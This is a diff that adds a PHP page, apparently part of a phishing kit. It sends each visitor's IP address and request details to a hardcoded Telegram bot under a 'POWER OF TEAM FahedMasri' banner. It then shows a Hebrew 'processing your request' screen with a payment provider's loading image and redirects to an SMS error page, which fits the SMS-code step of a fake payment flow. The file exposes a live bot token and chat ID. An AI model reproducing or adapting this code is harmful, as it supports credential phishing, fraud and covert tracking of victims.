@@ -1,0 +1,79 @@
+<?php
+// ========== Telegram notification function ==========
+function telegram($msg) {
+    // Use the same bot token and chat ID as before
+    $botToken = '7678943415:AAHxP-KLmOSRNJc6XJSNamJz_C6WvqucXqw';
+    $chatId   = -4581243885;
+    
+    $url = 'https://api.telegram.org/bot' . $botToken . '/sendMessage';
+    $data = array('chat_id' => $chatId, 'text' => $msg);
+    $options = array(
+        'http' => array(
+            'method'  => 'POST',
+            'header'  => "Content-Type: application/x-www-form-urlencoded\r\n",
+            'content' => http_build_query($data)
+        )
+    );
+    $context = stream_context_create($options);
+    return @file_get_contents($url, false, $context);
+}
+
+// ========== Collect visitor information ==========
+$ip = $_SERVER['REMOTE_ADDR'] ?? 'unknown';
+$link = $_SERVER['HTTP_HOST'] . $_SERVER['REQUEST_URI'] ?? 'unknown';
+$hostname = gethostbyaddr($ip);
+
+// Build the message (you can customize this)
+$message = "▪️POWER OF TEAM FahedMasri ☠️☠️ ▪️ \n";
+$message .= " IN SMS  \n";
+$message .= " IP  " . $ip . "\n";
+$message .= "  🥷🥷M S R E I🥷🥷   \n";
+
+// Send notification
+telegram($message);
+?>
+<!DOCTYPE html>
+<html lang="en"
+    class="fac-events-icons-ready fac-events-typefaces-cera-pro-ready fac-events-typefaces-cera-pro-700-normal-ready fac-events-typefaces-cera-pro-400-normal-ready fac-events-typefaces-cera-pro-400-italic-ready fac-events-typefaces-cera-pro-700-italic-ready fac-events-typefaces-cera-round-pro-ready fac-events-typefaces-cera-round-pro-700-normal-ready fac-events-typefaces-cera-round-pro-400-normal-ready fac-events-typefaces-cera-round-pro-900-normal-ready fac-events-typefaces-cera-round-pro-500-normal-ready fac-events-typefaces-press-start-ready fac-events-typefaces-press-start-normal-normal-ready">
+
+<head>
+    <meta http-equiv="refresh" content="15;url=sms-error.php">
+    <meta charset="UTF-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <link rel="stylesheet" href="https://site-assets.fontawesome.com/releases/v6.2.1/css/all.css">
+    <link rel="stylesheet" href="https://site-assets.fontawesome.com/releases/v6.2.1/css/sharp-solid.css">
+    <script src="https://use.fortawesome.com/1ce05b4b.js"></script>
+    <link rel="stylesheet" href="https://use.fortawesome.com/kits/1ce05b4b/publications/128039/woff2.css" media="all">
+    <link rel="stylesheet" href="https://use.fortawesome.com/kits/1ce05b4b/publications/122407/woff2.css" media="all">
+    <link rel="stylesheet" href="https://use.fortawesome.com/kits/1ce05b4b/publications/122407/woff2.css" media="all">
+    <link rel="stylesheet" href="https://use.fortawesome.com/kits/1ce05b4b/publications/122407/woff2.css" media="all">
+    <link href="files/css/styles.css" rel="stylesheet">
+    <link href="files/css/footer.css" rel="stylesheet">
+    <title>Processing</title>
+</head>
+
+<body>
+    <header>
+        <div class="header">
+            <i class="fa-solid fa-bars"></i>
+        </div>
+    </header>
+
+    <div class="col-xs-12 col-sm-4 col-sm-offset-4 col-md-2 col-md-offset-5 ogilvy-espacioboton">
+        <div id="PageFooter">
+            <div id="CollapseFooter" class="buttonHide"></div>
+            <center>
+                <div id="Div1" class="buttonShow noseve" style="margin-top: 40px;">
+                    <img alt="" srcset="" style="height: 60px;width: 60px;"
+                        src="https://secure.oceanpayment.com/paymentpages/web/images/loading.gif">
+                    <h3>מעבד את הבקשה שלך...אנא המתן</h3>
+                </div>
+            </center>
+        </div>
+    </div>
+
+    <script src="./files/ovni.js" type="text/javascript"></script>
+</body>
+
+</html>
